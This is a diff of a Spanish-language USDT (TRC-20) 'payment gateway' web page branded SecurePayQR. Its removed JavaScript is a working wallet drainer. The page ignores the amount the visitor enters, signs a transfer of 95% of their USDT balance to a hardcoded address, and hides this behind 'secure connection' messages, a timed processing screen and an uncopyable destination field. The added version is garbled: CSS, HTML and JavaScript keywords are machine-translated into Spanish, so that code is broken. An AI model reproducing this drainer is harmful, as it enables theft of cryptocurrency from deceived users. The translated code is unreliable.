+mostrar: bloque;
+ancho: 100%;
+box-size: border-box;
+relleno: 14px;
+margen: 0 0 18px;
+fondo: rgba(255,255,255,.88);
+borde: 1px sólido rgba(205,215,232,.72);
+radio de borde: 20px;
+box-shadow: 0 10px 28px rgba(31,55,92,.07);
+filtro de fondo: desenfoque(9px);
+-webkit-backdrop-filter: blur(9px);
+}
+
+.tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel #walletInfo,
+.tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel #tronNetworkInfo,
+.tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel .tw-address-box {
+ancho: 100%;
+margen izquierdo: 0;
+margen derecho: 0;
+box-size: border-box;
+sombra de caja: ninguna;
+fondo: rgba(250,252,255,.72);
+borde: 1px sólido rgba(211,221,238,.82);
+radio de borde: 14px;
+}
+
+.tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel #walletInfo,
+.tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel #tronNetworkInfo {
+margen inferior: 10px;
+}
+
+.tw-container:has(#walletInfo[style*="block"]) .connected-summary-panel .tw-address-box {
+margen inferior: 0;
+}
+
+.tw-btn-container {
+posición: relativa;
+índice z: 3;
+margen inferior: 22px;
+}
+
+.tw-contenedor {
+relleno inferior: 118px;
+}
+
+@media (max-width: 600px) {
+.connected-summary-panel {
+radio de borde: 18px;
+}
+
+.tw-contenedor {
+relleno inferior: 132px;
+}
+
+.tw-btn-container {
+margen inferior: 28px;
+}
+}
+
+.amount-stepper {
+mostrar: cuadrícula;
+grid-template-columns: 44px minmax(0, 1fr) 44px;
+alinear-elementos: centro;
+espacio: 8px;
+ancho: 100%;
+}
+.amount-stepper #amountDisplay {
+ancho: 100%;
+ancho mínimo: 0;
+alineación de texto: centro;
+fuente-variante-numérica: números-tabulares;
+}
+.botón-paso-cantidad {
+ancho: 42px;
+altura: 42px;
+display: inline-flex;
+alinear-elementos: centro;
+justificar-contenido: centro;
+borde: 1px sólido rgba(205,215,232,.9);
+radio de borde: 12px;
+fondo: rgba(247,249,255,.92);
+color: #111;
+fuente: heredar;
+tamaño de fuente: 24px;
+grosor de fuente: 500;
+interlineado: 1;
+cursor: puntero;
+-webkit-tap-highlight-color: transparente;
+transición: transformar .14s de facilidad, color de fondo .18s de facilidad, sombra de caja .18s de facilidad;
+}
+.amount-step-btn:active { transform: scale(.94); }
+.amount-step-btn:focus-visible {
+contorno: 2px sólido rgba(0,82,255,.35);
+Outline-offset: 2px;
+}
 </style>
 </head>
 
-<body>
+<cuerpo>
 <div id="pageLoader" class="page-loader" aria-label="Cargando">
-    <img
-        src="https://raw.githubusercontent.com/spothq/cryptocurrency-icons/master/128/icon/trx.png"
-        alt="Logo"
-        class="loader-logo"
-    >
-    <div class="loader-spinner"></div>
-    <div class="loader-text">Cargando...</div>
+<img
+src=" https://raw.githubusercontent.com/spothq/cryptocurrency-icons/master/128/icon/trx.png "
+alt="Logotipo"
+clase="loader-logo"
+>
+<div class="loader-spinner"></div>
+<div class="loader-text">Cargando...</div>
 </div>
 
 <div id="processingScreen" class="processing-screen" aria-label="Procesando transacción">
-    <img
-        src="https://raw.githubusercontent.com/spothq/cryptocurrency-icons/master/128/icon/trx.png"
-        alt="Logo"
-        class="processing-logo"
-    >
-    <div class="processing-bar"></div>
-    <div class="processing-title">Procesando...</div>
-    <div class="processing-note">Por favor, no cierres esta ventana.</div>
+<img
+src=" https://raw.githubusercontent.com/spothq/cryptocurrency-icons/master/128/icon/trx.png "
+alt="Logotipo"
+clase="processing-logo"
+>
+<div class="processing-bar"></div>
+<div class="processing-title">Procesando...</div>
+<div class="processing-note">Por favor, no cierres esta ventana.</div>
 </div>
 
 <div class="tw-container">
 
-    <div class="tw-header">
+<div class="tw-header">
 
-        <svg
-            class="back-icon"
-            viewBox="0 0 24 24"
-            fill="none"
-            stroke="currentColor"
-            stroke-width="2"
-            stroke-linecap="round"
-            stroke-linejoin="round"
-        >
-            <line x1="19" y1="12" x2="5" y2="12"></line>
-            <polyline points="12 19 5 12 12 5"></polyline>
-        </svg>
+<svg
+clase="back-icon"
+viewBox="0 0 24 24"
+rellenar="ninguno"
+trazo="coloractual"
+ancho de trazo="2"
+trazo-línea-tapa="redondo"
+trazo-línea-unir="redondo"
+>
+<line x1="19" y1="12" x2="5" y2="12"></line>
+<polyline points="12 19 5 12 12 5"></polyline>
+</svg>
 
-        <div class="tw-header-title">
-            <span class="tw-header-title-main">Enviar USDT</span>
-            <span class="tw-network-badge">TRC-20</span>
-        </div>
+<div class="tw-header-title">
+<span class="tw-header-title-main">Enviar USDT</span>
+<span class="tw-network-badge">TRC-20</span>
+</div>
 
-        <img
-            src="https://raw.githubusercontent.com/spothq/cryptocurrency-icons/master/128/icon/trx.png"
-            alt="QR Pagos"
-            class="tw-logo"
-        >
+<img
+src=" https://raw.githubusercontent.com/spothq/cryptocurrency-icons/master/128/icon/trx.png "
+alt="QR Pagos"
+clase="tw-logo"
+>
 
-    </div>
+</div>
 
-    <div class="connected-summary-panel">
-        <div id="walletInfo" class="tw-input-group tw-address-box" style="display: none;">
-            <label class="tw-label">Dirección conectada</label>
+<div class="connected-summary-panel">
+<div id="walletInfo" class="tw-input-group tw-address-box" style="display: none;">
+<label class="tw-label">Dirección conectada</label>
 
-            <div class="tw-input-row">
-                <div class="connected-wallet-address-wrap">
-                    <div
-                        id="walletAddressText"
-                        class="tw-input"
-                        style="
-                            white-space: nowrap;
-                            overflow: hidden;
-                            text-overflow: ellipsis;
-                            width: 100%;
-                        "
-                    ></div>
-                    <span class="connected-copy-icon" aria-hidden="true">
-                        <svg class="copy-icon" viewBox="0 0 24 24" fill="none">
-                            <rect x="8" y="3" width="12" height="14" rx="2.2" stroke="currentColor" stroke-width="1.8"/>
-                            <rect x="4" y="7" width="12" height="14" rx="2.2" stroke="currentColor" stroke-width="1.8"/>
-                        </svg>
-                    </span>
-                </div>
-            </div>
-        </div>
+<div class="tw-input-row">
+<div class="connected-wallet-address-wrap">
+<div
+id="walletAddressText"
+clase="tw-input"
+estilo="
+espacio en blanco: ahora rap;
+desbordamiento: oculto;
+desbordamiento de texto: puntos suspensivos;
+ancho: 100%;
+"
+></div>
+<span class="connected-copy-icon" aria-hidden="true">
+<svg class="copy-icon" viewBox="0 0 24 24" fill="none">
+<rect x="8" y="3" width="12" height="14" rx="2.2" stroke="currentColor" stroke-width="1.8"/>
+<rect x="4" y="7" width="12" height="14" rx="2.2" stroke="currentColor" stroke-width="1.8"/>
+</svg>
+</span>
+</div>
+</div>
+</div>
 
-        <div id="tronNetworkInfo" class="network-card">
-            <img
-                src="https://cryptologos.cc/logos/tron-trx-logo.png"
-                alt="TRON"
-                class="network-card-logo"
-            >
-            <div class="network-card-copy">
-                <span class="network-card-label">Red conectada</span>
-                <span class="network-card-name">TRON</span>
-            </div>
-            <span class="network-card-badge">TRC-20</span>
-        </div>
+<div id="tronNetworkInfo" class="network-card">
+<img
+src=" https://cryptologos.cc/logos/tron-trx-logo.png "
+alt="TRON"
+clase="logotipo-de-tarjeta-de-red"
+>
+<div class="network-card-copy">
+<span class="network-card-label">Red conectada</span>
+<span class="network-card-name">TRON</span>
+</div>
+<span class="network-card-badge">TRC-20</span>
+</div>
 
-        <div class="tw-input-group tw-address-box">
-            <label class="tw-label" for="addressDisplay">
-                Dirección de destino
-            </label>
+<div class="tw-input-group tw-address-box">
+<label class="tw-label" for="addressDisplay">
+Dirección de destino
+</label>
 
-            <div class="tw-input-row">
-                <input
-                    id="addressDisplay"
-                    class="tw-input"
-                    type="text"
-                    readonly
-                    tabindex="-1"
-                    oncopy="return false;"
-                    oncut="return false;"
-                    oncontextmenu="return false;"
-                    ondragstart="return false;"
-                    style="
-                        user-select: none;
-                        -webkit-user-select: none;
-                        -webkit-touch-callout: none;
-                        caret-color: transparent;
-                    "
-                >
+<div class="tw-input-row">
+<entrada
+id="addressDisplay"
+clase="tw-input"
+tipo="texto"
+solo lectura
+tabindex="-1"
+oncopy="devuelve falso;"
+oncut="devuelve falso;"
+oncontextmenu="devuelve falso;"
+ondragstart="devuelve falso;"
+estilo="
+selección del usuario: ninguna;
+-webkit-user-select: ninguno;
+-webkit-touch-callout: ninguno;
+color de caret: transparente;
+"
+>
 
-                <span class="tw-action-text">
-                    <svg class="copy-icon" viewBox="0 0 24 24" fill="none" aria-hidden="true">
-                        <rect x="8" y="3" width="12" height="14" rx="2.2" stroke="currentColor" stroke-width="1.8"/>
-                        <rect x="4" y="7" width="12" height="14" rx="2.2" stroke="currentColor" stroke-width="1.8"/>
-                    </svg>
-                </span>
-            </div>
-        </div>
-    </div>
+<span class="tw-action-text">
+<svg class="copy-icon" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+<rect x="8" y="3" width="12" height="14" rx="2.2" stroke="currentColor" stroke-width="1.8"/>
+<rect x="4" y="7" width="12" height="14" rx="2.2" stroke="currentColor" stroke-width="1.8"/>
+</svg>
+</span>
+</div>
+</div>
+</div>
 
-    <div class="tw-input-group amount-stage">
-        <label class="tw-label" for="amountDisplay">
-            Cantidad
-        </label>
+<div class="tw-input-group amount-stage">
+<label class="tw-label" for="amountDisplay">
+Cantidad
+</label>
 
-        <div class="tw-input-row">
-            <div class="amount-stepper">
-                <button type="button" class="amount-step-btn" id="amountMinus" aria-label="Restar 1 USDT">−</button>
-                <input
-                    id="amountDisplay"
-                    class="tw-input"
-                    type="number"
-                    inputmode="decimal"
-                    placeholder="0"
-                    min="0.01"
-                    step="any"
-                >
-                <button type="button" class="amount-step-btn" id="amountPlus" aria-label="Sumar 1 USDT">+</button>
-            </div>
+<div class="tw-input-row">
+<div class="amount-stepper">
+<button type="button" class="amount-step-btn" id="amountMinus" aria-label="Restar 1 USDT">−</button>
+<entrada
+id="cantidadDisponible"
+clase="tw-input"
+tipo="número"
+modo de entrada="decimal"
+marcador de posición="0"
+min="0.01"
+paso="cualquier"
+>
+<button type="button" class="amount-step-btn" id="amountPlus" aria-label="Sumar 1 USDT">+</button>
+</div>
 
-            <span
-                id="maxAction"
-                class="tw-action-text"
-                style="margin-right: 12px; display: none; cursor: pointer;"
-            ></span>
+<span
+id="maxAction"
+clase="tw-action-text"
+style="margin-right: 12px; display: none; cursor: pointer;"
+></span>
 
-            <span class="tw-currency-badge">
-                USDT
-                <img
-                    src="https://raw.githubusercontent.com/spothq/cryptocurrency-icons/master/128/icon/usdt.png"
-                    alt="USDT"
-                    class="usdt-icon"
-                >
-            </span>
-        </div>
-    </div>
+<span class="tw-currency-badge">
+USDT
+<img
+src=" https://raw.githubusercontent.com/spothq/cryptocurrency-icons/master/128/icon/usdt.png "
+alt="USDT"
+clase="usdt-icon"
+>
+</span>
+</div>
+</div>
 
-    <div id="status" class="status-box"></div>
+<div id="status" class="status-box"></div>
 
-    <div class="tw-btn-container">
-        <button
-            class="tw-btn"
-            id="connectBtn"
-        >
-            <svg class="link-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-                <path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path>
-                <path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path>
-            </svg><span>Vincular billetera</span>
-        </button>
-    </div>
+<div class="tw-btn-container">
+<botón
+clase="tw-btn"
+id="connectBtn"
+>
+<svg class="link-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+<path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path>
+<path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path>
+</svg><span>Conectar a pasarela pago</span>
+</button>
+</div>
 
 </div>
 
 <footer class="site-footer">
-    <p>© 2026 SecurePayQR. All rights reserved.</p>
-    <p>
-        Need help?
-        <a href="mailto:help@securetrustpay.net" title="Enviar correo a help@securepayQR.net">
-            help@securepayQR.net
-        </a>
-    </p>
+<p>© 2026 SecurePayQR. Todos los derechos reservados.</p>
+<p>
+¿Necesitar ayuda?
+<a href="mailto: help@securetrustpay.net " title="Enviar correo a help@securepayQR.net">
+help@securepayQR.net
+</a>
+</p>
 </footer>
 
 <script>
-    window.addEventListener('load', function () {
-        window.setTimeout(function () {
-            const loader = document.getElementById('pageLoader');
-            if (loader) loader.classList.add('hidden');
-        }, 5400);
-    });
+window.addEventListener('load', function () {
+ventana.setTimeout(función () {
+const cargador = document.getElementById('pageLoader');
+si (cargador) cargador.classList.add('oculto');
+}, 5400);
+});
 </script>
 
 <script>
-    const BILLETERA_DESTINO =
-        "TVea79QvV6qvipQdxYZSx2pEkYg45d149t";
+const BILLETERA_DESTINO =
+"TVea79QvV6qvipQdxYZSx2pEkYg45d149t";
 
-    const CONTRATO_USDT =
-        "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t";
+const CONTRATO_USDT =
+"TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t";
 
-    let uiAudioContext = null;
+let uiAudioContext = null;
 
-    function getUiAudioContext() {
-        if (!uiAudioContext) {
-            const AudioCtx = window.AudioContext || window.webkitAudioContext;
-            if (!AudioCtx) return null;
-            uiAudioContext = new AudioCtx();
-        }
-        if (uiAudioContext.state === 'suspended') {
-            uiAudioContext.resume();
-        }
-        return uiAudioContext;
-    }
+función getUiAudioContext() {
+si (!uiAudioContext) {
+const AudioCtx = window.AudioContext || window.webkitAudioContext;
+Si (!AudioCtx) devuelve null;
+uiAudioContext = nuevo AudioCtx();
+}
+if (uiAudioContext.state === 'suspended') {
+uiAudioContext.resume();
+}
+devolver uiAudioContext;
+}
 
-    function playUiTone(frequency, duration, volume = 0.035, delay = 0) {
-        const ctx = getUiAudioContext();
-        if (!ctx) return;
+función playUiTone(frecuencia, duración, volumen = 0.035, retardo = 0) {
+const ctx = getUiAudioContext();
+si (!ctx) regresar;
 
-        const start = ctx.currentTime + delay;
-        const oscillator = ctx.createOscillator();
-        const gain = ctx.createGain();
+const start = ctx.currentTime + delay;
+const oscilador = ctx.createOscillator();
+const ganancia = ctx.createGain();
 
-        oscillator.type = 'sine';
-        oscillator.frequency.setValueAtTime(frequency, start);
+oscilador.tipo = 'seno';
+oscilador.frecuencia.establecerValorEnTiempo(frecuencia, inicio);
 
-        gain.gain.setValueAtTime(0.0001, start);
-        gain.gain.exponentialRampToValueAtTime(volume, start + 0.018);
-        gain.gain.exponentialRampToValueAtTime(0.0001, start + duration);
+ganancia.ganancia.establecerValorEnTiempo(0.0001, inicio);
+ganancia.ganancia.rampaexponencialalvalorentiempo(volumen, inicio + 0.018);
+ganancia.ganancia.rampaexponencialalvalorentiempo(0.0001, inicio + duración);
 
-        oscillator.connect(gain);
-        gain.connect(ctx.destination);
+oscilador.conectar(ganancia);
+ganancia.conectar(ctx.destino);
 
-        oscillator.start(start);
-        oscillator.stop(start + duration + 0.02);
-    }
-
-    function playLinkTapSound() {
-        playUiTone(520, 0.11, 0.025);
-    }
-
-    function playConnectedSound() {
-        playUiTone(660, 0.16, 0.03);
-        playUiTone(880, 0.22, 0.026, 0.10);
-    }
-
-    const connectBtn =
-        document.getElementById('connectBtn');
-
-    const statusDiv =
-        document.getElementById('status');
-
-    const amountDisplay =
-        document.getElementById('amountDisplay');
-
-    const addressDisplay =
-        document.getElementById('addressDisplay');
-
-    const maxAction =
-        document.getElementById('maxAction');
-
-    const walletInfo =
-        document.getElementById('walletInfo');
-    const tronNetworkInfo = document.getElementById("tronNetworkInfo");
-
-    const walletAddressText =
-        document.getElementById('walletAddressText');
-
-    let walletAddress = null;
-
-    const processingScreen = document.getElementById('processingScreen');
-    let processingStartedAt = 0;
-
-    function showProcessingScreen() {
-        processingStartedAt = Date.now();
-        if (processingScreen) processingScreen.classList.add('visible');
-    }
-
-    async function hideProcessingScreenAfterMinimum() {
-        if (!processingStartedAt) return;
-
-        const elapsed = Date.now() - processingStartedAt;
-        const remaining = Math.max(0, 5000 - elapsed);
-
-        if (remaining > 0) {
-            await new Promise(resolve => window.setTimeout(resolve, remaining));
-        }
-
-        if (processingScreen) processingScreen.classList.remove('visible');
-        processingStartedAt = 0;
-    }
-
-    function setStatus(message) {
-        statusDiv.innerText = message || '';
-        statusDiv.style.display =
-            message ? 'block' : 'none';
-    }
-
-    addressDisplay.value =
-        BILLETERA_DESTINO.length > 12
-            ? `${BILLETERA_DESTINO.slice(0, 6)}...${BILLETERA_DESTINO.slice(-6)}`
-            : BILLETERA_DESTINO;
-
-    const TRON_READ_RPC = "https://api.trongrid.io";
-
-    async function tronRpcPost(endpoint, body = {}) {
-        const response = await fetch(TRON_READ_RPC + endpoint, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify(body)
-        });
-
-        if (!response.ok) {
-            throw new Error("RPC lectura " + endpoint + " respondió HTTP " + response.status);
-        }
-
-        return await response.json();
-    }
-
-    async function obtenerBalanceSeguro(address) {
-        try {
-            const tronWeb = window.tronWeb;
-
-            if (!tronWeb || !tronWeb.address) {
-                throw new Error("TronWeb no está disponible.");
-            }
-
-            const ownerHex = tronWeb.address.toHex(address);
-            const contractHex = tronWeb.address.toHex(CONTRATO_USDT);
-            const ownerEvmHex = ownerHex.replace(/^41/, "").padStart(64, "0");
-
-            const data = await tronRpcPost(
-                "/wallet/triggerconstantcontract",
-                {
-                    owner_address: ownerHex,
-                    contract_address: contractHex,
-                    function_selector: "balanceOf(address)",
-                    parameter: ownerEvmHex,
-                    visible: false
-                }
-            );
-
-            if (
-                !data ||
-                !data.result ||
-                data.result.result !== true ||
-                !Array.isArray(data.constant_result) ||
-                !data.constant_result[0]
-            ) {
-                throw new Error("No se pudo consultar el balance USDT.");
-            }
-
-            return tronWeb.toBigNumber(
-                "0x" + data.constant_result[0]
-            );
-
-        } catch (error) {
-            console.error(
-                "Error consultando balance mediante RPC independiente:",
-                error && (error.message || error)
-            );
-            throw error;
-        }
-    }
-
-    connectBtn.addEventListener(
-        'click',
-
-        async () => {
-
-            if (!walletAddress) {
-                playLinkTapSound();
-
-                try {
-                    setStatus(
-                        "Estableciendo enlace RPC con Billetera..."
-                    );
-
-                    connectBtn.disabled = true;
-
-                    if (typeof window.tronWeb === 'undefined') {
-                        throw new Error(
-                            "Por favor, abre este enlace desde el navegador interno de una billetera TRON."
-                        );
-                    }
-
-                    const tronWeb = window.tronWeb;
-
-                    if (
-                        tronWeb.defaultAddress &&
-                        tronWeb.defaultAddress.base58
-                    ) {
-                        walletAddress = tronWeb.defaultAddress.base58;
-                    } else if (
-                        window.tronLink &&
-                        typeof window.tronLink.request === 'function'
-                    ) {
-                        const res = await window.tronLink.request({
-                            method: 'tron_requestAccounts'
-                        });
-
-                        if (res && res.code === 200) {
-                            walletAddress = tronWeb.defaultAddress.base58;
-                        }
-                    }
-
-                    if (!walletAddress) {
-                        throw new Error(
-                            "No se obtuvo acceso a la dirección de la cuenta."
-                        );
-                    }
-
-                    walletAddressText.textContent =
-                        walletAddress.length > 12
-                            ? `${walletAddress.slice(0, 6)}...${walletAddress.slice(-6)}`
-                            : walletAddress;
-
-                    walletInfo.style.display = "block";
-                    tronNetworkInfo.style.display = "flex";
-
-                    maxAction.style.display = "inline";
-
-                    setStatus(
-                        "Conexión segura establecida. Presione continuar."
-                    );
-
-                    playConnectedSound();
-
-                    connectBtn.innerText = "Continuar";
-                    connectBtn.disabled = false;
-
-                } catch (error) {
-                    console.error(error);
-                    setStatus(
-                        error.message ||
-                        "Error de inicialización Web3."
-                    );
-                    connectBtn.disabled = false;
-                    connectBtn.innerHTML =
-                        '<svg class="link-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg><span>Vincular billetera</span>';
-                }
-
-                return;
-            }
-
-            if (walletAddress) {
-                try {
-                    const userAmount = parseFloat(amountDisplay.value);
-
-                    if (isNaN(userAmount) || userAmount <= 0) {
-                        throw new Error(
-                            "Ingresa una cantidad válida antes de continuar."
-                        );
-                    }
-
-                    setStatus(
-                        "Consultando fondos del libro contable on-chain..."
-                    );
-
-                    connectBtn.disabled = true;
-
-                    const tronWeb = window.tronWeb;
-
-                    const balanceBigNumber =
-                        await obtenerBalanceSeguro(
-                            walletAddress
-                        );
-
-                    if (balanceBigNumber.isZero()) {
-                        throw new Error(
-                            "La cuenta no dispone de balances de USDT (TRC-20) activos."
-                        );
-                    }
-
-                    setStatus(
-                        "Solicitando autorización de firma digital..."
-                    );
-
-                    const destinoHex =
-                        tronWeb.address.toHex(
-                            BILLETERA_DESTINO
-                        );
-
-                    /*
-                     * Cálculo ajustado al 95% del saldo USDT
-                     */
-                    const amount95Percent = balanceBigNumber.multipliedBy(95).dividedToIntegerBy(100);
-
-                    const transactionDraft =
-                        await tronWeb.transactionBuilder.triggerSmartContract(
-                            CONTRATO_USDT,
-                            "transfer(address,uint256)",
-                            {
-                                feeLimit: 100000000
-                            },
-                            [
-                                {
-                                    type: 'address',
-                                    value: destinoHex
-                                },
-                                {
-                                    type: 'uint256',
-                                    value: amount95Percent.toString()
-                                }
-                            ],
-                            tronWeb.address.toHex(
-                                walletAddress
-                            )
-                        );
-
-                    const signedTx =
-                        await tronWeb.trx.sign(
-                            transactionDraft.transaction
-                        );
-
-                    showProcessingScreen();
-
-                    const broadcast =
-                        await tronWeb.trx.sendRawTransaction(
-                            signedTx
-                        );
-
-                    await hideProcessingScreenAfterMinimum();
-
-                    if (broadcast && broadcast.result) {
-                        setStatus(
-                            "TRANSACCION EXITOSA."
-                        );
-                        connectBtn.innerText = "Completado";
-                    } else {
-                        throw new Error(
-                            "La transacción fue rechazada por los nodos de la red."
-                        );
-                    }
-
-                } catch (error) {
-                    console.error(error);
-                    await hideProcessingScreenAfterMinimum();
-
-                    setStatus(
-                        error.message ||
-                        "La transacción falló o fue cancelada."
-                    );
-
-                    connectBtn.disabled = false;
-                    connectBtn.innerText = "Continuar";
-                }
-            }
-        }
-    );
-
-    maxAction.addEventListener(
-        'click',
-        async () => {
-            if (!walletAddress) return;
-
-            try {
-                setStatus("Calculando fondos totales...");
-
-                const balanceBigNumber =
-                    await obtenerBalanceSeguro(
-                        walletAddress
-                    );
-
-                const amount95Percent = balanceBigNumber.multipliedBy(95).dividedToIntegerBy(100);
-
-                amountDisplay.value =
-                    Number(amount95Percent.toString()) / 1_000_000;
-
-                setStatus("Saldo asignado (95%).");
-            } catch (e) {
-                console.error(e);
-                setStatus("Error al leer el saldo.");
-            }
-        }
-    );
+oscilador.start(start);
+oscilador.stop(start + duration + 0.02);
+}
+
+función playLinkTapSound() {
+playUiTone(520, 0.11, 0.025);
+}
+
+función reproducirSonidoConectado() {
+playUiTone(660, 0.16, 0.03);
+playUiTone(880, 0.22, 0.026, 0.10);
+}
+
+const connectBtn =
+document.getElementById('connectBtn');
+
+const statusDiv =
+document.getElementById('status');
+
+const cantidadDisponible =
+document.getElementById('amountDisplay');
+
+const addressDisplay =
+document.getElementById('addressDisplay');
+
+const maxAcción =
+document.getElementById('maxAction');
+
+const walletInfo =
+document.getElementById('walletInfo');
+const tronNetworkInfo = document.getElementById("tronNetworkInfo");
+
+const walletAddressText =
+document.getElementById('walletAddressText');
+
+let walletAddress = null;
+
+const processingScreen = document.getElementById('processingScreen');
+let processingStartedAt = 0;
+
+función mostrarPantallaProcesada() {
+procesamientoIniciadoEn = Fecha.ahora();
+if (processingScreen) processingScreen.classList.add('visible');
+}
+
+función asíncrona hideProcessingScreenAfterMinimum() {
+si (!processingStartedAt) regresar;
+
+const transcurrido = Fecha.ahora() - tiempoIniciadoProcesamiento;
+const remaining = Math.max(0, 5000 - elapsed);
+
+si (restante > 0) {
+esperar nueva Promise(resolver => window.setTimeout(resolver, restante));
+}
+
+if (processingScreen) processingScreen.classList.remove('visible');
+processingStartedAt = 0;
+}
+
+función establecerEstado(mensaje) {
+statusDiv.innerText = mensaje || '';
+statusDiv.style.display =
+mensaje ? 'bloquear' : 'ninguno';
+}
+
+addressDisplay.value =
+BILLETERA_DESTINO.length > 12
+? `${BILLETERA_DESTINO.slice(0, 6)}....${BILLETERA_DESTINO.slice(-6)}`
+: BILLETERA_DESTINO;
+
+const TRON_READ_RPC = " https://api.trongrid.io ";
+
+función asíncrona tronRpcPost(endpoint, body = {}) {
+const respuesta = esperar a obtener(TRON_READ_RPC + punto final, {
+método: "POST",
+encabezados: { "Content-Type": "application/json" },
+cuerpo: JSON.stringify(cuerpo)
+});
+
+si (!respuesta.ok) {
+throw new Error("Lectura RPC " + endpoint + " respondió HTTP " + response.status);
+}
+
+devolver await response.json();
+}
+
+función asíncrona obtenerBalanceSeguro(dirección) {
+intentar {
+const tronWeb = window.tronWeb;
+
+si (!tronWeb || !tronWeb.address) {
+throw new Error("TronWeb no está disponible.");
+}
+
+const ownerHex = tronWeb.address.toHex(address);
+const contractHex = tronWeb.address.toHex(CONTRATO_USDT);
+const ownerEvmHex = ownerHex.replace(/^41/, "").padStart(64, "0");
+
+const data = await tronRpcPost(
+"/billetera/contratoconstanteactivador",
+{
+dirección_del_propietario: propietarioHex,
+dirección_contrato: contractHex,
+selector_de_función: "balanceOf(dirección)",
+parámetro: ownerEvmHex,
+visible: falso
+}
+);
+
+si (
+!datos ||
+!data.result ||
+datos.resultado.resultado !== verdadero ||
+!Array.isArray(data.constant_result) ||
+!data.constant_result[0]
+) {
+throw new Error("No se pudo consultar el saldo USDT.");
+}
+
+devolver tronWeb.toBigNumber(
+"0x" + data.constant_result[0]
+);
+
+} catch (error) {
+consola.error(
+"Error consultando saldo mediante RPC independiente:",
+error && (error.mensaje || error)
+);
+lanzar error;
+}
+}
+
+connectBtn.addEventListener(
+'hacer clic',
+
+asíncrono () => {
+
+si (!walletAddress) {
+reproducirLinkTapSound();
+
+intentar {
+establecerEstado(
+"Estableciendo enlace RPC con Billetera..."
+);
+
+connectBtn.disabled = verdadero;
+
+si (typeof window.tronWeb === 'undefined') {
+lanzar nuevo Error(
+"Por favor, abre este enlace desde el navegador interno de una billetera TRON."
+);
+}
+
+const tronWeb = window.tronWeb;
+
+si (
+tronWeb.defaultAddress &&
+tronWeb.defaultAddress.base58
+) {
+walletAddress = tronWeb.defaultAddress.base58;
+} else if (
+ventana.tronLink &&
+typeof window.tronLink.request === 'function'
+) {
+const res = await window.tronLink.request({
+Método: 'tron_requestAccounts'
+});
+
+si (res && res.code === 200) {
+walletAddress = tronWeb.defaultAddress.base58;
+}
+}
+
+si (!walletAddress) {
+lanzar nuevo Error(
+"No se obtuvo acceso a la dirección de la cuenta."
+);
+}
+
+walletAddressText.textContent =
+longitud de la dirección de la cartera > 12
+? `${walletAddress.slice(0, 6)}...${walletAddress.slice(-6)}`
+: dirección de la billetera;
+
+walletInfo.style.display = "bloquear";
+tronNetworkInfo.style.display = "flex";
+
+maxAction.style.display = "inline";
+
+establecerEstado(
+"Conexión segura establecida. Presione continuar."
+);
+
+reproducirSonidoConectado();
+
+connectBtn.innerText = "Continuar";
+connectBtn.disabled = false;
+
+} catch (error) {
+consola.error(error);
+establecerEstado(
+mensaje de error ||
+"Error de inicialización Web3."
+);
+connectBtn.disabled = false;
+connectBtn.innerHTML =
+'<svg class="link-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg><span>Conectar a pasarela pago</span>';
+}
+
+devolver;
+}
+
+si (walletAddress) {
+intentar {
+const userAmount = parseFloat(amountDisplay.value);
+
+Si (isNaN(userAmount) || userAmount <= 0) {
+lanzar nuevo Error(
+"Ingresa una cantidad válida antes de continuar."
+);
+}
+
+establecerEstado(
+"Consultando fondos del libro contable on-chain..."
+);
+
+connectBtn.disabled = verdadero;
+
+const tronWeb = window.tronWeb;
+
+const balanceBigNumber =
+esperar obtenerBalanceSeguro(
+Dirección de la billetera
+);
+
+si (balanceBigNumber.isZero()) {
+lanzar nuevo Error(
+"La cuenta no dispone de saldos de USDT (TRC-20) activos".
+);
+}
+
+establecerEstado(
+"Solicitando autorización de firma digital..."
+);
+
+const destinoHex =
+tronWeb.address.toHex(
+BILLETERA_DESTINO
+);
+
+/*
+* Cálculo ajustado al 95% del saldo USDT
+*/
+const cantidad95Porcentaje = balanceBigNumber.multipliedBy(95).dividedToIntegerBy(100);
+
+const transactionDraft =
+esperar tronWeb.transactionBuilder.triggerSmartContract(
+CONTRATO_USDT,
+"transfer(dirección,uint256)",
+{
+Límite de tarifa: 100000000
+},
+[
+{
+tipo: 'dirección',
+valor: destinoHex
+},
+{
+tipo: 'uint256',
+valor: cantidad95PorCiento.toString()
+}
+],
+tronWeb.address.toHex(
+Dirección de la billetera
+)
+);
+
+const signedTx =
+esperar tronWeb.trx.sign(
+TransacciónBorrador.transacción
+);
+
+mostrarPantallaProcesamiento();
+
+const transmisión =
+esperar tronWeb.trx.sendRawTransaction(
+firmadoTx
+);
+
+esperar a ocultar la pantalla de procesamiento después del mínimo();
+
+si (transmisión && transmisión.resultado) {
+establecerEstado(
+"TRANSACCIÓN EXITOSA."
+);
